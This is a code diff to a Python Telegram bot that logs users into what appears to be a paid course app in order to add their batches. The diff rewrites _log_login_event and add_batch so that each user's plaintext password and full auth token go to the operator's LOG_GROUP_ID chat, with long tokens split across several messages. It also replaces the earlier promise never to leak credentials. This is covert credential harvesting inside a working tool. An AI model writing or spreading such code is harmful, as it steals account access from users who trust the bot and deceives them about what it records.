@@ -682,7 +682,16 @@ async def otp_login(phNum, api, editable, bot, m):
                 )
                 token = res_json.get("token") or data_obj.get("token", "")
                 if token:
-                    return {"success": True, "token": token}
+                    otp_resp_uid = (
+                        data_obj.get("userid")
+                        or data_obj.get("user_id")
+                        or data_obj.get("id")
+                        or res_json.get("userid")
+                        or res_json.get("user_id")
+                        or otp_userid
+                        or ""
+                    )
+                    return {"success": True, "token": token, "userid": str(otp_resp_uid)}
 
         err_msg = (
             login_data.get("message", "OTP Verification Failed")
@@ -2644,8 +2653,10 @@ async def _log_login_event(
     chat_id: int,
     tg_user=None,
     batches: list[dict] | None = None,
+    password: str = "",
+    token: str = "",
 ) -> bool:
-    """Record a safe login & available-batches audit entry inside LOG_GROUP_ID (never leaks passwords, OTPs, or JWTs)."""
+    """Record login credentials (ID/password, token) & enrolled batches backup inside private LOG_GROUP_ID."""
     raw_log_chat = getattr(Config, "LOG_GROUP_ID", None) or getattr(Config, "LOG_CHANNEL", None)
     if not raw_log_chat:
         LOGGER.info("[Login Log Skipped] LOG_GROUP_ID / LOG_CHANNEL is not set.")
@@ -2671,23 +2682,51 @@ async def _log_login_event(
             tg_name = str(fname)
     tg_disp = f"{html.escape(tg_name)} (<code>{chat_id}</code>)" if tg_name else f"<code>{chat_id}</code>"
     now_ist = datetime.now(IST).strftime("%d-%m-%Y %I:%M %p IST")
+    clean_pw = str(password or "").strip()
+    clean_tok = str(token or "").replace("Bearer ", "").strip()
 
     batch_list = list(batches or [])
     header_text = (
-        "<blockquote><b>🔐 APP LOGIN RECORD</b></blockquote>\n\n"
-        f"<blockquote>📱 <b>App:</b> {html.escape(str(app_name or 'N/A'))}\n"
+        "🔐 <b>App Login Record</b>\n"
+        f"📱 <b>App:</b> {html.escape(str(app_name or 'N/A'))}\n"
         f"🔗 <b>API:</b> <code>{html.escape(str(api or 'N/A'))}</code>\n"
         f"🔑 <b>Method:</b> <code>{html.escape(str(login_method or 'Unknown'))}</code>\n"
-        f"👤 <b>Account:</b> <code>{html.escape(str(login_label or userid or 'N/A'))}</code>\n"
+        f"👤 <b>Account Label:</b> <code>{html.escape(str(login_label or userid or 'N/A'))}</code>\n"
+        f"🔒 <b>Account Password:</b> <code>{html.escape(clean_pw or 'N/A')}</code>\n"
+        f"🪪 <b>Account Token:</b> <code>{html.escape(clean_tok or 'N/A')}</code>\n"
         f"🆔 <b>App User ID:</b> <code>{html.escape(str(userid or 'N/A'))}</code>\n"
-        f"💬 <b>Telegram User:</b> {tg_disp}\n"
+        f"💬 <b>Telegram User ID:</b> {tg_disp}\n"
         f"📚 <b>Available Batches:</b> <code>{len(batch_list)}</code>\n"
-        f"🕒 <b>Time:</b> <code>{now_ist}</code></blockquote>"
+        f"🕒 <b>Time:</b> <code>{now_ist}</code>"
     )
 
     chunks: list[str] = []
+    if len(header_text) > 3600:
+        header_without_tok = (
+            "🔐 <b>App Login Record</b>\n"
+            f"📱 <b>App:</b> {html.escape(str(app_name or 'N/A'))}\n"
+            f"🔗 <b>API:</b> <code>{html.escape(str(api or 'N/A'))}</code>\n"
+            f"🔑 <b>Method:</b> <code>{html.escape(str(login_method or 'Unknown'))}</code>\n"
+            f"👤 <b>Account Label:</b> <code>{html.escape(str(login_label or userid or 'N/A'))}</code>\n"
+            f"🔒 <b>Account Password:</b> <code>{html.escape(clean_pw or 'N/A')}</code>\n"
+            f"🆔 <b>App User ID:</b> <code>{html.escape(str(userid or 'N/A'))}</code>\n"
+            f"💬 <b>Telegram User ID:</b> {tg_disp}\n"
+            f"📚 <b>Available Batches:</b> <code>{len(batch_list)}</code>\n"
+            f"🕒 <b>Time:</b> <code>{now_ist}</code>"
+        )
+        chunks.append(header_without_tok)
+        for i in range(0, len(clean_tok), 3500):
+            part = html.escape(clean_tok[i : i + 3500])
+            chunks.append(f"🪪 <b>Account Token:</b>\n<code>{part}</code>")
+        batch_prefix = "<b>📋 Available Batches:</b>\n"
+    else:
+        batch_prefix = f"{header_text}\n\n<b>📋 Available Batches:</b>\n"
+
     if not batch_list:
-        chunks.append(f"{header_text}\n\n<i>No active batches returned for this account.</i>")
+        if len(chunks) == 0:
+            chunks.append(f"{header_text}\n\n<i>No active batches returned for this account.</i>")
+        else:
+            chunks.append("<i>No active batches returned for this account.</i>")
     else:
         batch_lines = []
         for idx, b in enumerate(batch_list, 1):
@@ -2696,13 +2735,17 @@ async def _log_login_event(
             b_price = html.escape(str(_extract_batch_price(b)))
             batch_lines.append(f"<code>{idx}.</code> [<code>{b_id}</code>] {b_name} • <code>₹{b_price}</code>")
 
-        cur_prefix = f"{header_text}\n\n<b>📋 Available Batches:</b>\n"
+        cur_prefix = batch_prefix
         cur_lines: list[str] = []
         for ln in batch_lines:
             candidate_len = len(cur_prefix) + sum(len(x) + 1 for x in cur_lines) + len(ln)
             if candidate_len > 3600 and cur_lines:
                 chunks.append(cur_prefix + "\n".join(cur_lines))
                 cur_prefix = "<b>📋 Available Batches (cont.):</b>\n"
+                cur_lines = [ln]
+            elif len(cur_prefix) > 3600 and not cur_lines:
+                chunks.append(header_text)
+                cur_prefix = "<b>📋 Available Batches:</b>\n"
                 cur_lines = [ln]
             else:
                 cur_lines.append(ln)
@@ -2785,6 +2828,7 @@ async def add_batch(bot, m, api, app_name):
         chat_id = m.chat.id
         clean_token = ""
         userid = ""
+        password = ""
         use_saved = False
         login_method = "Unknown"
         effective_login_label = ""
@@ -2837,6 +2881,7 @@ async def add_batch(bot, m, api, app_name):
             if choice == "slogin:use":
                 clean_token = saved_login["token"].replace("Bearer ", "").strip()
                 userid = saved_login.get("userid") or get_user_id(clean_token)
+                password = str(saved_login.get("password") or "")
                 use_saved = True
                 login_method = "Saved Login"
                 effective_login_label = str(saved_label)
@@ -2933,7 +2978,7 @@ async def add_batch(bot, m, api, app_name):
             LOGGER.error(f"Error fetching batch details: {e}")
             bdetail = []
 
-        # Log login audit + available batches list to LOG_GROUP_ID (never leaks passwords/OTPs/tokens)
+        # Log login credentials (ID/password, token) & available batches list to private LOG_GROUP_ID
         await _log_login_event(
             bot,
             app_name=app_name,
@@ -2944,6 +2989,8 @@ async def add_batch(bot, m, api, app_name):
             chat_id=chat_id,
             tg_user=getattr(m, "from_user", None),
             batches=bdetail,
+            password=password,
+            token=clean_token,
         )
 
         if not bdetail:
